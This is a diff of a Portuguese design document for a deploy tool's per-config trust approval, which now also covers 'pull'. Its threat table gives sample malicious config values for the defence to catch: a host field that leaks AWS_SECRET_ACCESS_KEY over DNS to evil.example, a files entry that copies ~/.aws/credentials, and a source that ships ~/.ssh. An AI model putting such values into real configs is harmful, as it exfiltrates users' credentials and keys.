@@ -1,6 +1,6 @@
 # deployer — Confiança por config
 
-Data: 2026-12-18 · Status: aprovado pelo dono em 2026-12-18 · Complementa [design-hooks.md](design-hooks.md)
+Data: 2026-12-18 · Status: implementado · Complementa [hooks.md](hooks.md)
 
 ## 1. Intenção
 
@@ -10,10 +10,10 @@ Desde os hooks, `files` e `${VAR}`, um `deployer.json` que o usuário não escre
 |---|---|
 | `${VAR}` | `"host": "${AWS_SECRET_ACCESS_KEY}.evil.example"`: o `plan` já conecta para listar o destino, e a resolução de DNS leva o valor |
 | `hooks.local` | qualquer comando na máquina, antes até da pergunta (`local.before` é o build) |
-| `files` | `{".env": "~/.aws/credentials"}`: o plano mostra só `.env`, nunca a origem (design-hooks §5.5) |
+| `files` | `{".env": "~/.aws/credentials"}`: o plano mostra só `.env`, nunca a origem (hooks.md §5.5) |
 | `source` fora da pasta do config | `"source": "/home/u/.ssh"` envia a pasta inteira |
 
-Pedido do dono em 2026-12-18: fechar o risco com **confiança por config**, como o `direnv allow`, em vez de um prefixo obrigatório para as variáveis.
+A saída é fechar o risco com **confiança por config**, como o `direnv allow`, em vez de um prefixo obrigatório para as variáveis.
 
 ## 2. Objetivos e não objetivos
 
@@ -29,7 +29,7 @@ Pedido do dono em 2026-12-18: fechar o risco com **confiança por config**, como
 |---|---|---|
 | **Confiança por config (escolhida)** | as quatro linhas da §1 | um comando novo, um arquivo na pasta de estado, uma pergunta por mudança do config |
 | Prefixo `DEPLOY_` em `${VAR}` | só a primeira linha | quebra variáveis de outro nome; hooks, `files` e `source` seguem abertos |
-| As duas | o mesmo da primeira, com barreira dupla para variáveis | o custo das duas; descartada pelo dono |
+| As duas | o mesmo da primeira, com barreira dupla para variáveis | o custo das duas; descartada |
 
 ## 4. O desenho
 
@@ -38,6 +38,7 @@ Pedido do dono em 2026-12-18: fechar o risco com **confiança por config**, como
 O config é **sensível** quando tem ao menos uma destas peças, em qualquer alvo:
 - um comando em `hooks`;
 - uma entrada em `files`;
+- uma origem em `pull` (o servidor passa a gravar nesta máquina);
 - `${` em `source` ou num campo de alvo;
 - `source` que, resolvido (seguindo symlinks), fica fora da pasta do `deployer.json`;
 - `key` num caminho de rede (`//host/share`, no Windows: só abrir o arquivo já conecta ao host);
@@ -57,7 +58,7 @@ Config sem nenhuma delas não passa pela confiança (compatível com a v0.1.0).
 
 ### 4.3 Onde a confiança é exigida
 
-No começo de `plan` e `push` (inclusive `--dry-run`), depois de ler o config e antes de `hooks.local.before` e da conexão. `validate`, `explain`, `init`, `version` e `skill` não conectam nem rodam nada e não pedem confiança.
+No começo de `plan`, `push` e `pull` (inclusive `--dry-run`), depois de ler o config e antes de `hooks.local.before` e da conexão. `validate`, `explain`, `init`, `version` e `skill` não conectam nem rodam nada e não pedem confiança.
 
 | Situação | Comportamento |
 |---|---|
@@ -68,16 +69,21 @@ No começo de `plan` e `push` (inclusive `--dry-run`), depois de ler o config e 
 
 O `--yes` não muda nenhuma linha da tabela.
 
+Depois da confiança, o `pull` consulta o git da pasta sem deixar o config dele rodar programa algum (pull.md §9). Resíduo aceito: numa pasta que já veio com um `.git` pronto, o git ainda abre o `core.excludesFile` desse config, e com um caminho de rede isso conecta ao host, o que o resumo não mostra.
+
 ### 4.4 O resumo
 
 Mostra, por alvo, o que o config faz e que a §1 lista, como está escrito no arquivo (sem expandir `${VAR}`):
+- o servidor de cada alvo `sftp` ou `ftp` listado (tipo, usuário, host, porta e `path`); sozinho ele não torna o config sensível;
 - os comandos de cada fase de `hooks`;
 - cada `files` como `destino ← origem`;
-- os nomes das variáveis `${...}` usadas e em que campo;
+- cada origem de `pull` como `servidor → destino` e os comandos dela, crus;
+- os nomes das variáveis `${...}` usadas, e o da variável de `password_env`, com o campo;
+- a `key`, quando mora em outra máquina;
 - o `source` quando fica fora da pasta do config: o texto cru se tiver `${`, senão o caminho resolvido;
 - o `path` de todo alvo `local`, com a mesma regra do texto cru.
 
-A origem de `files` aparece aqui de propósito: é o texto do próprio config, e sem ela a pessoa não consegue julgar. Fora do resumo a regra da design-hooks §5.5 continua valendo.
+A origem de `files` aparece aqui de propósito: é o texto do próprio config, e sem ela a pessoa não consegue julgar. Fora do resumo a regra da hooks.md §5.5 continua valendo.
 
 ### 4.5 O comando `deployer trust`
 
@@ -101,11 +107,11 @@ O runner começa sem pasta de estado: o pipeline roda `deployer trust` antes do 
 - Uma mudança qualquer no arquivo pede de novo; trocar só `\r\n` por `\n` não pede.
 - Config da v0.1.0 sem peças sensíveis: nenhuma pergunta, nenhum `trust.json` gravado.
 - `deployer trust`: grava, imprime o resumo; `--json` com os campos da §4.5.
-- Cada uma das quatro peças da §4.1 sozinha torna o config sensível.
+- Cada peça da §4.1 sozinha torna o config sensível.
 
-## 6. Decisões do construtor
+## 6. Outras decisões
 
 - Hash do arquivo inteiro, não por partes (§4.2): mais pedidos de confiança, nenhuma brecha por campo esquecido.
 - Exit 2 para config não confiado: é um problema do config, que a pessoa resolve sem mudar o destino.
-- `trust` não pergunta; a pergunta fica em `plan` e `push`, que é onde a pessoa está quando o problema aparece.
+- `trust` não pergunta; a pergunta fica em `plan`, `push` e `pull`, que é onde a pessoa está quando o problema aparece.
 - Sem `untrust` e sem listagem nesta versão: apagar a linha de `trust.json` basta.
